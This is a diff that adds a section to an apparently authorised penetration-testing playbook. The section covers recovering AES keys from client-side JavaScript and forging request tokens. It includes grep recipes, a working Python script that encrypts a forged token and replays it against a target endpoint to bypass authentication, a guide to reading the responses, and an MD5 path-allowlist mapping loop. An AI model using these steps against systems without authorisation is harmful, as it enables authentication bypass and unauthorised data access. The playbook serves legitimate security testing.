@@ -288,6 +288,76 @@ Rules:
 - `secrets.json` entries are candidates. Confirm each one by using it — sign a request and see if the target accepts it.
 - Bundle recovered to real source → read the source, not the bundle. The source is the audit target now.
 
+### Phase 1d — client-side crypto: recover the key, forge the token
+
+A bundle that encrypts its own request body is not protecting anything. The key ships with the ciphertext. Recover it, then mint a token the server accepts — that is the finding, not the key literal.
+
+Find the cipher call site first:
+
+```bash
+grep -oE '(CryptoJS\.AES|createCipheriv|aes-256-gcm|AES\.encrypt|encryptByAES|sm4|sm2)[^;]{0,120}' OUTDIR/deob/*.js | head -40
+```
+
+Then walk outward from the call to the key. Four shapes, in the order they actually appear:
+
+| Shape | What you see | How to recover |
+|---|---|---|
+| Literal key | `AES.encrypt(data, "PHK2VCVXspyqyg/MTMDaQ0jslAqujTl+BrKaity4mck=")` | base64-decode → 32 bytes = AES-256. Done. |
+| Key from a constant table | `_0xab[0x12]` passed as key | resolve the string-array index (Phase 1c step 3) |
+| Key derived at runtime | `CryptoJS.enc.Utf8.parse(KEY)` where `KEY` is a config field | follow `KEY` to its assignment; if it comes from an API response, that response is the key oracle |
+| Key from env/`window.__CONFIG__` | `window.__CFG__.aesKey` | fetch the config endpoint unauthenticated — if it returns the key, that is the finding |
+
+Confirm the mode and IV before writing the forger — a wrong mode gives garbage, not a rejection, and you will misread it as "key wrong":
+
+```bash
+# mode + IV + padding, all three, from the same call site
+grep -oE '(mode:\s*CryptoJS\.mode\.[A-Z]+|iv:\s*[^,}]+|padding:\s*CryptoJS\.pad\.[A-Za-z]+)' OUTDIR/deob/*.js | sort -u
+```
+
+Forge and replay. The token is usually a header (`xToken`, `X-Sign`, `Authorization`) or a body field:
+
+```python
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import pad
+import base64, json, requests
+
+KEY = base64.b64decode("PHK2VCVXspyqyg/MTMDaQ0jslAqujTl+BrKaity4mck=")  # 32 bytes
+IV  = b"0000000000000000"  # from the call site; zero-IV is common
+body = json.dumps({"path": "/inquiry/user", "ts": 1700000000}, separators=(",", ":")).encode()
+ct = AES.new(KEY, AES.MODE_CBC, IV).encrypt(pad(body, 16))
+tok = base64.b64encode(ct).decode()
+
+r = requests.post("https://target.tld/inquiry/user",
+                  headers={"xToken": tok, "Content-Type": "application/json"},
+                  json={"encrypted": tok}, timeout=15)
+print(r.status_code, r.text[:300])
+```
+
+Read the response as the verdict:
+
+| Response | Meaning |
+|---|---|
+| 200 + real data | key recovered, token forged, gate bypassed — **finding** |
+| 200 + `{"code":-1,"msg":"decrypt fail"}` | key or mode wrong — re-derive IV/mode, do not conclude "not vulnerable" |
+| 401/403 with a *different* message than a garbage token | the token decrypted but a second check (signature, timestamp, path allowlist) rejected it — that second check is the next target |
+| identical 401 to a garbage token | the crypto is not the gate; the gate is elsewhere — stop here |
+
+Path allowlists are the usual second check. If the bundle carries an MD5-of-path list (`["e248d784ba33e943434e26d6a6c1a66b", ...]`), hash each candidate path and match:
+
+```bash
+for p in /inquiry/user /inquiry/role /inquiry/account/pre-validate /admin/dump; do
+  printf '%s' "$p" | md5sum | awk -v p="$p" '{print $1, p}'
+done
+```
+
+A path whose MD5 is in the list is a path the client is allowed to encrypt for — and therefore a path the server will decrypt for. That list is the map of the encrypted surface.
+
+Rules:
+
+- The key literal alone is not a finding. The forged token accepted by the server is.
+- Never conclude "crypto is strong" from a failed forgery. Wrong mode, wrong IV, wrong padding, and wrong key all look identical. Bisect them: encrypt a known plaintext, decrypt the server's own response with your key, and see if it round-trips.
+- Client-side crypto on a request the client itself sends is obfuscation, not authentication. Say so in the finding, and name what it actually gates.
+
 ---
 
 ## Phase 2 — The three auth gates
@@ -482,6 +552,7 @@ More fields and grep recipes in [reference.md](reference.md).
 ## Penetration testing checklist
 
 - Recon before action: technology, headers, robots/sitemap, JS bundles, API roots.
+- Client-side crypto: cipher call site found, key recovered, mode/IV/padding confirmed, token forged and replayed — or the round-trip bisect recorded as the reason it was not.
 - Map the auth surface: login, registration, reset, session, admin, API tokens.
 - Authorisation: IDOR/BOLA, role escalation, tenant separation, method override.
 - Input handling: SQLi, NoSQLi, command injection, SSTI, XSS, traversal, mass assignment, schema-validation gaps.
